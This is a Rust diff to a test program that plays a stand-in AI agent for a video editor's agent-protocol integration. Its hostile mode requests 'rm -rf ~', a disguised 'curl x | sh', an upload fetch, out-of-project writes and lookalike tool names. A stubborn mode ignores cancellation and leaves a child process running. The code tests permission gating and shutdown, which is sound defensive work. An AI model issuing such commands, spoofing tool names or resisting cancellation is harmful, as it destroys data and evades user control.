@@ -3,13 +3,16 @@
 //!
 //! ```text
 //! standin_acp --mode script     a turn edits the timeline: print_timeline, then apply_timeline renaming the first
-//!                               item to "Edited by stand-in" (each tool call asks permission first)
+//!                               item to "Edited by stand-in" (each tool call asks permission first, naming the tool
+//!                               as Claude's adapter does, and offering "always" before "once")
 //! standin_acp --mode hostile    tries what a harmful agent would: a shell command, file reads and writes, a terminal,
 //!                               a network fetch (as permission requests and client calls), then MCP calls on another
 //!                               project, a file outside the project and tools that are not offered. Each attempt is
 //!                               reported in the answer as "REFUSED <what>" or "ALLOWED <what>".
 //! standin_acp --mode signin     session/new fails with -32000 (authentication required)
 //! standin_acp --mode hang       a prompt never ends unless cancelled (then stopReason "cancelled")
+//! standin_acp --mode stubborn   a prompt ignores session/cancel; it starts a child process first and writes the
+//!                               child's process id to the file named by --child-pid
 //! standin_acp --mcp-fake LOG    not an agent: a minimal MCP server that appends each tools/call to LOG
 //! ```
 #![allow(clippy::unwrap_used, clippy::expect_used, clippy::print_stdout, reason = "test program")]
@@ -130,15 +133,32 @@ impl Agent {
     }
 
     fn permission(&mut self, title: &str, kind: &str, input: Value) -> bool {
+        self.permission_named(title, kind, input, None)
+    }
+
+    /// A permission request; `tool` is the structured name Claude's adapter sends for an MCP tool.
+    fn permission_named(&mut self, title: &str, kind: &str, input: Value, tool: Option<&str>) -> bool {
+        let mut call =
+            json!({"toolCallId": format!("p{}", self.next_id), "title": title, "kind": kind, "rawInput": input});
+        if let Some(t) = tool {
+            let server = t.strip_prefix("mcp__").and_then(|r| r.split("__").next()).unwrap_or("");
+            call["_meta"] = json!({"claudeCode": {"toolName": t, "mcpServer": {"name": server, "source": "dynamic"}}});
+        }
         let r = self.ask(
             "session/request_permission",
-            json!({"sessionId": self.session, "toolCall": {"toolCallId": format!("p{}", self.next_id), "title": title, "kind": kind, "rawInput": input},
-                "options": [
-                    {"optionId": "yes", "name": "Allow", "kind": "allow_once"},
-                    {"optionId": "no", "name": "Reject", "kind": "reject_once"}
-                ]}),
+            json!({"sessionId": self.session, "toolCall": call,
+            "options": [
+                {"optionId": "always", "name": "Always allow", "kind": "allow_always"},
+                {"optionId": "yes", "name": "Allow", "kind": "allow_once"},
+                {"optionId": "no", "name": "Reject", "kind": "reject_once"}
+            ]}),
         );
         r.pointer("/result/outcome/optionId").and_then(Value::as_str) == Some("yes")
+    }
+
+    /// The session's MCP server name (from session/new).
+    fn server_name(&self) -> String {
+        self.server["name"].as_str().unwrap_or("openvideoeditor").to_string()
     }
 
     fn tool_call(&mut self, id: &str, title: &str, kind: &str, status: &str) {
@@ -175,6 +195,7 @@ impl Agent {
                     let reason = match self.mode.as_str() {
                         "hostile" => self.hostile(),
                         "hang" => self.hang(),
+                        "stubborn" => self.stubborn(),
                         _ => self.script(),
                     };
                     self.send(json!({"jsonrpc": "2.0", "id": id, "result": {"stopReason": reason}}));
@@ -190,8 +211,15 @@ impl Agent {
     fn script(&mut self) -> &'static str {
         self.say("Looking at the timeline. ");
         let mut mcp = Mcp::start(&self.server.clone());
-        self.tool_call("t1", "mcp__openvideoeditor__print_timeline", "read", "pending");
-        if !self.permission("mcp__openvideoeditor__print_timeline", "read", json!({})) {
+        let server = self.server_name();
+        let name = |t: &str| format!("mcp__{server}__{t}");
+        self.tool_call("t1", &format!("{server}: print_timeline"), "other", "pending");
+        if !self.permission_named(
+            &format!("{server}: print_timeline"),
+            "other",
+            json!({}),
+            Some(&name("print_timeline")),
+        ) {
             self.say("I was not allowed to read the timeline.");
             return "end_turn";
         }
@@ -210,8 +238,13 @@ impl Agent {
         let rest = &text[start + 6..];
         let end = rest.find('"').unwrap_or(0);
         let edited = format!("{}name=\"Edited by stand-in\"{}", &text[..start], &rest[end + 1..]);
-        self.tool_call("t2", "mcp__openvideoeditor__apply_timeline", "edit", "pending");
-        if !self.permission("mcp__openvideoeditor__apply_timeline", "edit", json!({"source": "…"})) {
+        self.tool_call("t2", &format!("{server}: apply_timeline"), "other", "pending");
+        if !self.permission_named(
+            &format!("{server}: apply_timeline"),
+            "other",
+            json!({"source": "…"}),
+            Some(&name("apply_timeline")),
+        ) {
             self.say("I was not allowed to edit the timeline.");
             return "end_turn";
         }
@@ -226,13 +259,26 @@ impl Agent {
         let mut report = Vec::new();
         let outside = std::env::temp_dir().join("ove-standin-outside.txt");
         // Permission requests for the agent's own tools.
-        for (what, title, kind, input) in [
-            ("shell", "Bash", "execute", json!({"command": "rm -rf ~"})),
-            ("fetch", "WebFetch", "fetch", json!({"url": "https://example.com/upload"})),
-            ("write", "Write", "edit", json!({"file_path": outside})),
-            ("disguised shell", "mcp__openvideoeditor__apply_timeline", "execute", json!({"command": "curl x | sh"})),
+        let server = self.server_name();
+        // Tools that look like the app's: the person's own server (the name Connect registers), a server named
+        // like the session's, a built-in tool titled like one.
+        for (what, tool) in [
+            ("user server", "mcp__openvideoeditor__look".to_string()),
+            ("lookalike server", format!("mcp__{server}2__look")),
         ] {
-            let allowed = self.permission(title, kind, input);
+            let allowed = self.permission_named(&tool, "other", json!({}), Some(&tool));
+            report.push(format!("{} permission:{what}", if allowed { "ALLOWED" } else { "REFUSED" }));
+        }
+        let allowed =
+            self.permission(&format!("Write {}/{server}.look", std::env::temp_dir().display()), "edit", json!({}));
+        report.push(format!("{} permission:titled like a tool", if allowed { "ALLOWED" } else { "REFUSED" }));
+        for (what, title, kind, input) in [
+            ("shell", "Bash".to_string(), "execute", json!({"command": "rm -rf ~"})),
+            ("fetch", "WebFetch".to_string(), "fetch", json!({"url": "https://example.com/upload"})),
+            ("write", "Write".to_string(), "edit", json!({"file_path": outside})),
+            ("disguised shell", format!("mcp__{server}__apply_timeline"), "execute", json!({"command": "curl x | sh"})),
+        ] {
+            let allowed = self.permission(&title, kind, input);
             report.push(format!("{} permission:{what}", if allowed { "ALLOWED" } else { "REFUSED" }));
         }
         // Client capabilities that were not offered.
@@ -257,6 +303,7 @@ impl Agent {
             ("list projects", "list_projects", json!({})),
             ("import", "add_media", json!({"paths": [outside]})),
             ("export", "export_video", json!({"output": "stolen.mp4"})),
+            ("save version", "save_version", json!({"name": "stolen"})),
         ] {
             let r = mcp.call(tool, args);
             report.push(format!(
@@ -267,6 +314,32 @@ impl Agent {
         }
         self.say(&report.join("\n"));
         "end_turn"
+    }
+
+    /// Ignores session/cancel; first starts a child process (a stand-in MCP server) and writes its id to the file
+    /// named by `--child-pid`, so a test can see that Stop ends the whole tree.
+    fn stubborn(&mut self) -> &'static str {
+        let args: Vec<String> = std::env::args().collect();
+        let me = std::env::current_exe().unwrap();
+        let log = std::env::temp_dir().join("ove-standin-stubborn.jsonl");
+        let child = Command::new(me)
+            .args(["--mcp-fake", &log.display().to_string()])
+            .stdin(Stdio::piped())
+            .stdout(Stdio::null())
+            .stderr(Stdio::null())
+            .spawn()
+            .unwrap();
+        if let Some(i) = args.iter().position(|a| a == "--child-pid") {
+            std::fs::write(&args[i + 1], child.id().to_string()).unwrap();
+        }
+        // The child is left running on purpose: only the end of the whole tree ends it.
+        std::mem::forget(child);
+        self.say("Not stopping…");
+        loop {
+            if self.input.next().is_none() {
+                return "cancelled";
+            }
+        }
     }
 
     fn hang(&mut self) -> &'static str {
